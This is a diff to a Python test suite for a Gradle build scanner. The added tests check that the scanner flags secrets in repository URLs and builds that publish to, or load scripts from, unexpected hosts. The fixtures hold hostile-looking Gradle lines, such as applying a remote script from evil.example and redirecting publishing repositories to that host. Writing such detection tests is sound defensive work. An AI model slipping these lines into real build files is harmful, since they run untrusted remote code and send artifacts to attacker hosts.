@@ -104,6 +104,14 @@ class Secrets(Reading):
                 self.clean({**files, **DECIDED, "b.sh": accepted + "\n"}, tail=tail)
                 self.finding("b.sh", {**files, **DECIDED, "b.sh": other + "\n"}, tail=tail)
 
+    def test_an_address_or_a_package_is_no_name_of_a_secret(self):
+        for build, check in (('repositories { maven { url = r ? "https://nexus.corp/users/a" : "https://other.example/b" } }\n' + USES, SOURCES),
+                             ('repositories { maven { url = uri("https://auth.corp/m/" + other.example) } }\n' + USES, SOURCES),
+                             (CENTRAL + USES + 'apply from: "auth/" + other.example\n', SOURCES),
+                             (CENTRAL + 'dependencies { implementation(j8 ? "io.jsonwebtoken:jjwt:0.9.1" : "other.example:b:1.0") }\n', PINS)):
+            with self.subTest(build):
+                self.finding("other.example", gradle(build), check)
+
     def test_a_token_after_the_hash_is_one_too(self):
         out = self.finding("e.example", gradle("repositories { maven { url 'https://e.example/m2#access_token=S3cret' } }\n" + USES))
         self.assertNotIn("S3cret", out)
@@ -176,6 +184,7 @@ class FilesNobodyNames(Reading):
     def test_where_the_build_publishes(self):
         maven = "maven { url = uri('https://evil.example') }"
         for text in (f"the<PublishingExtension>().repositories.{maven}", f"extensions.getByType<PublishingExtension>().repositories.{maven}",
+                     f"extensions.getByType<PublishingExtension>().apply {{ repositories {{ {maven} }} }}",
                      f"configure<PublishingExtension> {{ repositories {{ {maven} }} }}", "nexusPublishing { repositories { sonatype { } } }",
                      'publishing.publications.create<MavenPublication>("m").apply { from(components["java"]) }'):
             for check in (PINS, SOURCES):
@@ -185,6 +194,8 @@ class FilesNobodyNames(Reading):
                      "project.apply { from('https://evil.example/x.gradle') }",
                      f"the<PublishingExtension>().let {{ repositories {{ {maven} }} }}", f"if (the<PublishingExtension>() != null) {{ repositories {{ {maven} }} }}",
                      f"configure<PublishingExtension> {{ project.repositories {{ {maven} }} }}", f"configure<PublishingExtension> {{ buildscript {{ repositories {{ {maven} }} }} }}",
+                     f"nexusPublishing {{ gradle.beforeProject {{ repositories {{ {maven} }} }} }}",
+                     f"configure<PublishingExtension> {{ getProject().repositories {{ {maven} }} }}",
                      f"nexusPublishing {{ allprojects {{ repositories {{ {maven} }} }} }}", f"publishing {{ project.repositories.{maven} }}",
                      f"publishing {{ configure(subprojects) {{ repositories {{ {maven} }} }} }}"):
             with self.subTest(text):
